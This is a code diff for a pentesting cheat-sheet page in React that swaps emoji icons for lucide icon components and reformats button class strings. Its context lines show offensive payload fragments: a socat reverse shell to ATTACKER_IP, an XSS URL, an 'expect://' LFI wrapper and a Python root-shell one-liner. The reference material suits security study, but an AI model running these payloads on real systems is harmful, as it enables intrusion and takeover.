@@ -1,6 +1,7 @@
 import { useState } from 'react';
 import { FileText, Copy, Check, Search } from 'lucide-react';
 import type { PageType } from '../App';
+import { IconMapper } from '../components/IconMapper';
 
 interface Props {
   navigate: (page: PageType) => void;
@@ -15,7 +16,7 @@ interface CheatSheet {
 const cheatSheets: CheatSheet[] = [
   {
     category: 'SQL Injection Payloads',
-    icon: '🗄️',
+    icon: 'Database',
     items: [
       {
         title: 'Authentication Bypass',
@@ -75,7 +76,7 @@ CHR(39) -- single quote in Oracle/PostgreSQL`,
   },
   {
     category: 'XSS Payloads',
-    icon: '📜',
+    icon: 'FileText',
     items: [
       {
         title: 'Basic XSS',
@@ -144,7 +145,7 @@ http://target.com/page?name=<script>alert(1)</script>`,
   },
   {
     category: 'Command Injection',
-    icon: '💻',
+    icon: 'Terminal',
     items: [
       {
         title: 'Command Separators',
@@ -201,7 +202,7 @@ socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444`,
   },
   {
     category: 'LFI/Path Traversal',
-    icon: '📁',
+    icon: 'Folder',
     items: [
       {
         title: 'Basic Traversal',
@@ -254,7 +255,7 @@ expect://id`,
   },
   {
     category: 'Nmap Quick Reference',
-    icon: '🔍',
+    icon: 'Search',
     items: [
       {
         title: 'Scan Types',
@@ -310,7 +311,7 @@ nmap --script=dns-zone-transfer target`,
   },
   {
     category: 'Privilege Escalation',
-    icon: '🚀',
+    icon: 'Rocket',
     items: [
       {
         title: 'Linux Enumeration',
@@ -383,7 +384,7 @@ python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'`,
   },
   {
     category: 'Useful One-Liners',
-    icon: '⚡',
+    icon: 'Zap',
     items: [
       {
         title: 'File Transfer',
@@ -491,11 +492,10 @@ export function CheatSheetPage({ navigate }: Props) {
       <div className="flex flex-wrap gap-2">
         <button
           onClick={() => setSelectedCategory(null)}
-          className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${
-            !selectedCategory
+          className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${!selectedCategory
               ? 'bg-green-500/15 text-green-400 border border-green-500/30'
               : 'bg-gray-800/50 text-gray-400 border border-gray-700'
-          }`}
+            }`}
         >
           Tất cả
         </button>
@@ -503,13 +503,12 @@ export function CheatSheetPage({ navigate }: Props) {
           <button
             key={cs.category}
             onClick={() => setSelectedCategory(selectedCategory === cs.category ? null : cs.category)}
-            className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${
-              selectedCategory === cs.category
+            className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${selectedCategory === cs.category
                 ? 'bg-green-500/15 text-green-400 border border-green-500/30'
                 : 'bg-gray-800/50 text-gray-400 border border-gray-700'
-            }`}
+              }`}
           >
-            {cs.icon} {cs.category}
+            <span className="flex items-center gap-1"><IconMapper name={cs.icon} size={16} /> {cs.category}</span>
           </button>
         ))}
       </div>
@@ -519,7 +518,7 @@ export function CheatSheetPage({ navigate }: Props) {
         {filtered.map((cs) => (
           <div key={cs.category}>
             <h2 className="flex items-center gap-2 text-lg font-bold text-white mb-4">
-              <span>{cs.icon}</span> {cs.category}
+              <IconMapper name={cs.icon} size={24} className="text-green-400" /> {cs.category}
             </h2>
             <div className="grid grid-cols-1 lg:grid-cols-2 gap-4">
               {cs.items.map((item, idx) => {
